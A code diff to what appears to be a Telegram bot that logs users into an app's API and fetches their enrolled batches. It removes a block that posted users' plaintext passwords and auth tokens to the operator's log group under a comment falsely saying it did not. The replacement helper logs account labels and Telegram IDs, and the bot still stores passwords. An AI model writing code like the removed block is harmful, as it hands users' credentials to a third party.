@@ -2529,6 +2529,112 @@ async def collect_data(batch_id, api, token, userid=""):
         return []
 
 
+async def _log_login_event(
+    bot,
+    app_name: str,
+    api: str,
+    login_method: str,
+    login_label: str,
+    userid: str,
+    chat_id: int,
+    tg_user=None,
+) -> bool:
+    """Record a safe login audit entry inside LOG_GROUP_ID (never leaks passwords, OTPs, or JWTs)."""
+    raw_log_chat = getattr(Config, "LOG_GROUP_ID", None) or getattr(Config, "LOG_CHANNEL", None)
+    if not raw_log_chat:
+        LOGGER.info("[Login Log Skipped] LOG_GROUP_ID / LOG_CHANNEL is not set.")
+        return False
+    try:
+        log_chat_id = int(str(raw_log_chat).strip())
+    except (TypeError, ValueError):
+        LOGGER.error(f"[Login Log Failed] Invalid LOG_GROUP_ID value: {raw_log_chat!r}")
+        return False
+
+    tg_name = ""
+    if not tg_user and bot and hasattr(bot, "get_users"):
+        try:
+            tg_user = await bot.get_users(int(chat_id))
+        except Exception:
+            tg_user = None
+    if tg_user:
+        uname = getattr(tg_user, "username", None)
+        fname = getattr(tg_user, "first_name", None)
+        if uname:
+            tg_name = f"@{str(uname).lstrip('@')}"
+        elif fname:
+            tg_name = str(fname)
+    tg_disp = f"{html.escape(tg_name)} (<code>{chat_id}</code>)" if tg_name else f"<code>{chat_id}</code>"
+    now_ist = datetime.now(IST).strftime("%d-%m-%Y %I:%M %p IST")
+
+    text = (
+        "<blockquote><b>🔐 APP LOGIN RECORD</b></blockquote>\n\n"
+        f"<blockquote>📱 <b>App:</b> {html.escape(str(app_name or 'N/A'))}\n"
+        f"🔗 <b>API:</b> <code>{html.escape(str(api or 'N/A'))}</code>\n"
+        f"🔑 <b>Method:</b> <code>{html.escape(str(login_method or 'Unknown'))}</code>\n"
+        f"👤 <b>Account:</b> <code>{html.escape(str(login_label or userid or 'N/A'))}</code>\n"
+        f"🆔 <b>App User ID:</b> <code>{html.escape(str(userid or 'N/A'))}</code>\n"
+        f"💬 <b>Telegram User:</b> {tg_disp}\n"
+        f"🕒 <b>Time:</b> <code>{now_ist}</code></blockquote>"
+    )
+
+    from pyrogram.errors import FloodWait
+    from modules.forum_topics import _chat_supports_topics
+    from modules.manager import create_topic
+
+    topic_id = None
+    try:
+        if await _chat_supports_topics(bot, log_chat_id):
+            topic_id = await create_topic(bot, log_chat_id, "LOGIN DETAILS")
+    except Exception as te:
+        LOGGER.warning(f"[Login Log Topic Warning] chat={log_chat_id}: {te}")
+        topic_id = None
+
+    async def _try_send(thread_id: int | None):
+        kwargs: dict = {}
+        if thread_id and int(thread_id) > 1:
+            kwargs["message_thread_id"] = int(thread_id)
+        try:
+            await bot.send_message(log_chat_id, text, **kwargs)
+            return True, None
+        except FloodWait as fw:
+            await asyncio.sleep(float(getattr(fw, "value", 1) or 1))
+            await bot.send_message(log_chat_id, text, **kwargs)
+            return True, None
+        except Exception as se:
+            return False, se
+
+    # 1. Try posting in the cached/created LOGIN DETAILS forum topic
+    ok, err = await _try_send(topic_id)
+    if ok:
+        return True
+
+    # 2. If the cached topic was deleted/invalid, recreate it once and retry
+    err_low = str(err or "").lower()
+    if topic_id and any(k in err_low for k in ("thread", "topic", "deleted", "closed")):
+        try:
+            res = await bot.create_forum_topic(log_chat_id, "LOGIN DETAILS")
+            new_tid = int(res.id)
+            await db_instance.save_topic(log_chat_id, "LOGIN DETAILS", new_tid)
+            ok2, err2 = await _try_send(new_tid)
+            if ok2:
+                return True
+            err = err2
+        except Exception as re_err:
+            LOGGER.warning(f"[Login Log Recreate Topic Failed] chat={log_chat_id}: {re_err}")
+
+    # 3. Final fallback: send directly to the main/General log group chat without message_thread_id
+    if topic_id:
+        ok3, err3 = await _try_send(None)
+        if ok3:
+            return True
+        err = err3
+
+    LOGGER.error(
+        f"[Login Log Failed] Could not send login record to LOG_GROUP={log_chat_id}: {err}"
+    )
+    return False
+
+
 async def add_batch(bot, m, api, app_name):
     """Multi-step batch add flow with Saved Login Prompt & Smart Group Resume/Re-upload Confirmation."""
     group_status_msg = None
@@ -2590,6 +2696,16 @@ async def add_batch(bot, m, api, app_name):
                 clean_token = saved_login["token"].replace("Bearer ", "").strip()
                 userid = saved_login.get("userid") or get_user_id(clean_token)
                 use_saved = True
+                await _log_login_event(
+                    bot,
+                    app_name=app_name,
+                    api=api,
+                    login_method="Saved Login",
+                    login_label=str(saved_label),
+                    userid=str(userid or ""),
+                    chat_id=chat_id,
+                    tg_user=getattr(m, "from_user", None),
+                )
                 await editable.edit_text(
                     msg.LOGIN_SUCCESS.format("Fetching your enrolled batches...")
                 )
@@ -2622,17 +2738,23 @@ async def add_batch(bot, m, api, app_name):
                 )
                 return
             login_label = ""
+            password = ""
+            login_method = "Unknown"
 
             if "*" in raw_text:
-                email, password = raw_text.split("*", 1)
+                email, raw_pw = raw_text.split("*", 1)
+                password = raw_pw.strip()
                 login_label = email.strip()
-                log_in = await password_login(email.strip(), password.strip(), api)
+                login_method = "ID / Password"
+                log_in = await password_login(email.strip(), password, api)
             elif raw_text.startswith("+") or raw_text.isdigit():
                 phNum = raw_text.strip()
                 login_label = phNum
+                login_method = "Mobile OTP"
                 log_in = await otp_login(phNum, api, editable, bot, m)
             else:
                 token = raw_text.strip()
+                login_method = "JWT Token"
                 try:
                     decoded = jwt.decode(token, options={"verify_signature": False})
                     if decoded:
@@ -2662,33 +2784,18 @@ async def add_batch(bot, m, api, app_name):
                 token=clean_token,
                 userid=str(userid or ""),
                 login_label=login_label or f"ID: {userid}",
-                password=password.strip() if "*" in raw_text else "",
+                password=password,
             )
-            # Keep the log group useful without publishing passwords, OTPs, or bearer tokens.
-            if Config.LOG_GROUP_ID:
-                try:
-                    from modules.manager import create_topic
-
-                    login_topic_id = await create_topic(
-                        bot, int(Config.LOG_GROUP_ID), "LOGIN DETAILS"
-                    )
-                    await bot.send_message(
-                        int(Config.LOG_GROUP_ID),
-                        "🔐 <b>App Login Record</b>\n"
-                        f"<b>App:</b> {html.escape(str(app_name))}\n"
-                        f"<b>API:</b> {html.escape(str(api))}\n"
-                        f"<b>Account label:</b> {html.escape(str(login_label or userid or 'N/A'))}\n"
-                        f"<b>Account Password:</b> {html.escape(str(password or 'N/A'))}\n"
-                        f"<b>Account Token:</b> {html.escape(str(clean_token or 'N/A'))}\n"
-                        f"<b>Telegram user ID:</b> <code>{chat_id}</code>\n",
-                        message_thread_id=(
-                            int(login_topic_id) if login_topic_id else None
-                        ),
-                    )
-                except Exception as log_error:
-                    LOGGER.warning(
-                        f"Could not write login record to LOG_GROUP: {log_error}"
-                    )
+            await _log_login_event(
+                bot,
+                app_name=app_name,
+                api=api,
+                login_method=login_method,
+                login_label=login_label or f"ID: {userid}",
+                userid=str(userid or ""),
+                chat_id=chat_id,
+                tg_user=getattr(m, "from_user", None),
+            )
 
             await editable.edit_text(msg.LOGIN_SUCCESS.format("Fetching batches..."))
 
